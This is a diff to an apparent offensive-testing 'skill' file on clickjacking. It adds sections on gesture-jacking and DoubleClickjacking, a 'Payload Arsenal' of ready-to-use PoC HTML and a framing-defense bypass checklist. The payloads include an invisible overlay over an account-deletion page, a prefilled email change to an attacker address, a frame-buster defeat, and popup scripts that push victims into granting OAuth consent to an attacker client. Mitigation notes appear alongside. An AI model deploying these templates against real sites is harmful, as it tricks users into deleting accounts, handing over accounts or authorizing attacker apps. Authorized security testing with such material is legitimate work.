@@ -1,7 +1,7 @@
 ---
 name: godmode-clickjacking
-description: "Clickjacking / UI-redress testing for authorized web engagements: iframe framing attacks and overlays, X-Frame-Options and CSP frame-ancestors detection and bypass (missing/misconfigured headers, precedence quirks, frame-buster defeats), drag-and-drop data exfiltration, XSSI/text-field injection overlays, and the 2024/2025 DoubleClickjacking technique (double-click timing to defeat X-Frame-Options, SameSite and framing busters for OAuth-consent / one-click actions). Includes ready-to-use PoC HTML generation. Load when a sensitive action can be triggered by a single interaction and framing/UI-redress protections may be missing or bypassable."
-version: "1.0.0"
+description: "Clickjacking / UI-redress testing for authorized web engagements: iframe framing attacks and overlays, X-Frame-Options and CSP frame-ancestors detection and bypass (missing/misconfigured headers, precedence quirks, frame-buster defeats), drag-and-drop data exfiltration, XSSI/text-field injection overlays, the 2024 gesture-jacking / Cross-Window Forgery technique (fragment-focus + held keypress) and the 2024/2025 DoubleClickjacking technique (double-click timing to defeat X-Frame-Options, SameSite and framing busters for OAuth-consent / one-click actions). Includes ready-to-use PoC HTML generation. Load when a sensitive action can be triggered by a single interaction and framing/UI-redress protections may be missing or bypassable. Companion arsenal.md (PoC templates) and bypasses.md (framing-header + buster defeat tree)."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application (browser UI)"
@@ -69,6 +69,14 @@ sources:
   - title: "MDN — CSP: frame-ancestors"
     url: "https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Content-Security-Policy/frame-ancestors"
     kind: docs
+  - title: "textslashplain (Eric Lawrence) — Attacker Techniques: Gesture-Jacking"
+    url: "https://textslashplain.com/2024/03/27/attacker-techniques-gesture-jacking/"
+    date: "2024-03"
+    kind: research
+  - title: "The Register — Clickjacking heir 'gesture-jacking' / cross-window forgery"
+    url: "https://www.theregister.com/2024/04/03/clickjacking_heir_gesture_jacking/"
+    date: "2024-04"
+    kind: blog
 ---
 
 # Clickjacking (UI Redressing) — Offensive Testing Methodology
@@ -178,6 +186,26 @@ If the page only uses JavaScript frame-busting (`if (top != self) top.location =
 
 Modern frame-busting with `frame-ancestors` can't be defeated this way — use DoubleClickjacking instead.
 
+### Gesture-jacking / Cross-Window Forgery (2024) — the precursor to DoubleClickjacking
+
+Yibelo's earlier technique (also documented by Eric Lawrence) exploits a browser behavior: when a URL has a fragment `#id`, the browser **focuses the first element whose `id` matches**, so keyboard input is directed to it. The attacker lures the victim to **hold Enter or Space** on an innocuous decoy (e.g. "hold the key to prove you're human"); the attacker then opens the sensitive target in a popup navigated to `#confirmButtonId`, so the still-active keypress activates that focused button.
+
+```html
+<!-- Gesture-jacking — conceptual PoC. Authorized testing only. -->
+<h1>Hold the SPACE key to verify you are human...</h1>
+<script>
+addEventListener('keydown', e => {
+  if (e.key === ' ' || e.key === 'Enter') {
+    // Open the sensitive action with a fragment that focuses its confirm button by id.
+    window.open('https://target.example/oauth/authorize?client_id=ATTACKER&...#allow-button', '_blank');
+    // The victim's held keypress lands on the now-focused "#allow-button".
+  }
+});
+</script>
+```
+
+Why it works and how to kill it: the fragment-focus behavior is intended and browser vendors have no plans to change it, so the defense is app-side — **remove `id` attributes from critical buttons or randomize them per page load**, require a deliberate click (not keyboard activation) for sensitive confirms, and use `frame-ancestors`. Reported against sites like Coinbase and Yahoo for a logged-in victim. This is the conceptual parent of DoubleClickjacking.
+
 ### DoubleClickjacking (2024/2025) — defeats X-Frame-Options, frame-ancestors and SameSite
 
 Researcher Paulos Yibelo's technique exploits the *timing between the two clicks of a double-click* and does **not require framing the target**, so it sidesteps `X-Frame-Options`, CSP `frame-ancestors`, and SameSite cookies. The victim double-clicks on an innocuous decoy (often a fake CAPTCHA); between the first and second click the attacker swaps what sits under the cursor so the **second click lands on a sensitive button on the real site** (e.g. OAuth "Authorize").
@@ -218,6 +246,41 @@ Where a sensitive endpoint returns data as executable JS/JSONP, including it cro
 
 ---
 
+## Payload Arsenal
+
+Curated PoC templates covering the framing and no-framing paths. The **full set** — opacity/overlay scaffolds with precise alignment, nested-iframe and sandbox frame-buster defeats, the complete DoubleClickjacking and gesture-jacking scaffolds, drag-and-drop exfil, and per-action prefill templates — is in [`arsenal.md`](arsenal.md). Fire only at test accounts you own, hosted on your own origin.
+
+```html
+<!-- 1. Classic opacity overlay: invisible target on top, decoy lure underneath -->
+<style>#t{position:absolute;top:0;left:0;width:1000px;height:700px;opacity:.0001;z-index:2}
+#d{position:absolute;z-index:1}</style>
+<div id="d"><button style="position:absolute;top:330px;left:430px">Claim prize</button></div>
+<iframe id="t" src="https://target.example/account/delete"></iframe>
+
+<!-- 2. Prefilled-parameter clickjacking (GET-driven sensitive action) -->
+<iframe src="https://target.example/account/email?email=attacker@evil.test"></iframe>
+
+<!-- 3. Frame-buster defeat (JS-only busting): sandbox without allow-top-navigation -->
+<iframe src="https://target.example/..." sandbox="allow-forms allow-scripts"></iframe>
+```
+
+```html
+<!-- 4. DoubleClickjacking (no framing; defeats XFO / frame-ancestors / SameSite) -->
+<button id="s">Verify you are human (double-click)</button>
+<script>
+document.getElementById('s').addEventListener('mousedown', () => {
+  const w = window.open('https://target.example/oauth/authorize?client_id=ATTACKER&...', '_blank');
+  setTimeout(() => { location.href = 'https://attacker.example/done'; }, 0);
+});
+</script>
+
+<!-- 5. Gesture-jacking (held keypress + #fragment focus; no framing) -->
+<script>addEventListener('keydown', e => { if(e.key===' '||e.key==='Enter')
+  window.open('https://target.example/oauth/authorize?...#allow-button','_blank'); });</script>
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Keep this table dated and sourced; refresh on every `last_verified` bump.
@@ -228,12 +291,16 @@ Keep this table dated and sourced; refresh on every `last_verified` bump.
 | ongoing | **Header coverage gaps** — framing headers present on main page but missing on sub-paths/legacy/API views/subdomains | Inconsistent header deployment | OWASP / PortSwigger |
 | ongoing | **XFO inconsistency** — `ALLOW-FROM` is obsolete, XFO unevenly implemented; `frame-ancestors` is the authoritative control (and overrides XFO where both set) | Older/edge browsers | MDN frame-ancestors; OWASP cheat sheet |
 | ongoing | **Frame-buster defeats** — `sandbox` without `allow-top-navigation`, onbeforeunload/204 cancels | JS-only frame-busting | PortSwigger clickjacking |
+| 2024-03 | **Gesture-jacking / Cross-Window Forgery** — `#id` fragment focuses a button; a held Enter/Space on the decoy activates it in a popped target window; no framing, SameSite irrelevant | Sites with id'd sensitive buttons (reported: Coinbase, Yahoo) | Yibelo; Eric Lawrence (textslashplain); The Register. Fix: remove/randomize button `id`, require click not keypress |
+| ongoing | **Browser/vendor stance** — fragment-focus and rapid window-switch are "intended"; no shipped browser header yet (a `Double-Click-Protection`-style header was only *proposed*) — mitigation remains client-side | All major browsers | The Hacker News / CyberInsider; disable sensitive buttons until a verified gesture |
 
-Don't invent CVE numbers; cite the vendor advisory for any product-specific clickjacking CVE.
+Don't invent CVE numbers; cite the vendor advisory for any product-specific clickjacking CVE. Gesture-jacking and DoubleClickjacking are recent and browser-behavior-dependent — confirm current browser behavior and cite the original disclosure.
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
+
+The **full framing-defense bypass tree** — every XFO/CSP gap and precedence quirk, the complete frame-buster defeat catalogue, and the no-framing escalation path (gesture-jacking → DoubleClickjacking) with the exact control each defeats — is in [`bypasses.md`](bypasses.md).
 
 ```text
 # Framing-header bypass checklist:
@@ -243,8 +310,10 @@ Don't invent CVE numbers; cite the vendor advisory for any product-specific clic
 - frame-ancestors typo'd (frame-ancestor, missing directive) or set to a broad allowlist you can satisfy
 - Report-Only CSP (Content-Security-Policy-Report-Only) does NOT enforce -> still framable
 - frame-ancestors present but action reachable via a DIFFERENT endpoint without it
-# When framing is genuinely blocked everywhere:
-- use DoubleClickjacking (no framing required) for one-click sensitive actions
+- XFO ALLOW-FROM relied on (obsolete, ignored by modern browsers) -> effectively no protection
+# When framing is genuinely blocked everywhere (no-framing escalation):
+- gesture-jacking: held Enter/Space + #id fragment focus on a popped target window
+- DoubleClickjacking: double-click timing + window swap (no framing required)
 ```
 
 ---
